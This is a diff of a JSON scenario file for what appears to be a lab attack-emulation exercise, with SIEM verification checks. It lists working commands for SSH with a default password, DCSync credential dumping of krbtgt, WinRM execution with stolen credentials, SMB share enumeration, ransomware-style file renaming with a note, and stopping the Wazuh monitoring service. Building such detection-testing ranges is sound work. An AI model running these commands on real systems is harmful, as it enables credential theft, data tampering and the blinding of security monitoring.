@@ -3,7 +3,7 @@
     {
       "title": "First access: log in to the VPN machine and find the domain login on it",
       "on_node": "affiliate",
-      "command": "sshpass -p admin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@10.80.30.5 cat /opt/vpn/ldap.conf | tee /tmp/ldap.conf",
+      "command": "sshpass -p admin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@vpn-edge cat /opt/vpn/ldap.conf | tee /tmp/ldap.conf",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -15,13 +15,13 @@
       "verify": {
         "kind": "exec",
         "on_node": "siem",
-        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"vpn-edge\"' | grep '\"id\":\"5715\"' | grep -q '10.80.30\\.40\"'"
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"name\":\"vpn-edge\"' | grep '\"id\":\"5715\"' | grep -qF \"\\\"$(getent hosts affiliate | awk '{print $1}')\\\"\""
       }
     },
     {
       "title": "Credential theft: copy the password data of the domain",
       "on_node": "affiliate",
-      "command": "impacket-secretsdump -just-dc-user krbtgt 'labforge.local/svc-vpn:VpnBind!2024@10.80.30.20' | tee /tmp/dcsync.txt",
+      "command": "impacket-secretsdump -just-dc-user krbtgt 'labforge.local/svc-vpn:VpnBind!2024@lab-dc' | tee /tmp/dcsync.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -39,7 +39,7 @@
     {
       "title": "Find the password of the file server in a script on the domain controller",
       "on_node": "affiliate",
-      "command": "nxc winrm 10.80.30.20 -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'type C:\\Scripts\\backup.cmd' | tee /tmp/backup.txt",
+      "command": "nxc winrm --http-timeout 40 lab-dc -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'type C:\\Scripts\\backup.cmd' | tee /tmp/backup.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -49,7 +49,7 @@
     {
       "title": "Share discovery: list and open every share on the file server",
       "on_node": "affiliate",
-      "command": "nxc smb 10.80.30.30 --local-auth -u svc-backup -p 'ChangeMeOnce!' --shares | tee /tmp/shares.txt",
+      "command": "nxc smb files --local-auth -u svc-backup -p 'ChangeMeOnce!' --shares | tee /tmp/shares.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -67,7 +67,7 @@
     {
       "title": "Mass file changes: rename the finance files and leave a note",
       "on_node": "affiliate",
-      "command": "echo 'Exercise only. Nothing is encrypted.' > /tmp/README-RECOVER.txt; smbclient //10.80.30.30/finance -U 'svc-backup%ChangeMeOnce!' -c 'rename finance-1.txt finance-1.txt.locked; rename finance-2.txt finance-2.txt.locked; rename finance-3.txt finance-3.txt.locked; rename finance-4.txt finance-4.txt.locked; rename finance-5.txt finance-5.txt.locked; rename finance-6.txt finance-6.txt.locked; rename finance-7.txt finance-7.txt.locked; rename finance-8.txt finance-8.txt.locked; put /tmp/README-RECOVER.txt README-RECOVER.txt'",
+      "command": "echo 'Exercise only. Nothing is encrypted.' > /tmp/README-RECOVER.txt; smbclient //files/finance -U 'svc-backup%ChangeMeOnce!' -c 'rename finance-1.txt finance-1.txt.locked; rename finance-2.txt finance-2.txt.locked; rename finance-3.txt finance-3.txt.locked; rename finance-4.txt finance-4.txt.locked; rename finance-5.txt finance-5.txt.locked; rename finance-6.txt finance-6.txt.locked; rename finance-7.txt finance-7.txt.locked; rename finance-8.txt finance-8.txt.locked; put /tmp/README-RECOVER.txt README-RECOVER.txt'",
       "verify": {
         "kind": "exec",
         "on_node": "files",
@@ -93,6 +93,6 @@
   ],
   "break": {
     "on_node": "affiliate",
-    "command": "nxc winrm 10.80.30.20 -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'net stop WazuhSvc' | tee /tmp/break.txt; grep -qi stopped /tmp/break.txt && sleep 100"
+    "command": "nxc winrm --http-timeout 40 lab-dc -d labforge.local -u svc-vpn -p 'VpnBind!2024' -x 'net stop WazuhSvc' | tee /tmp/break.txt; grep -qi stopped /tmp/break.txt && sleep 100"
   }
 }
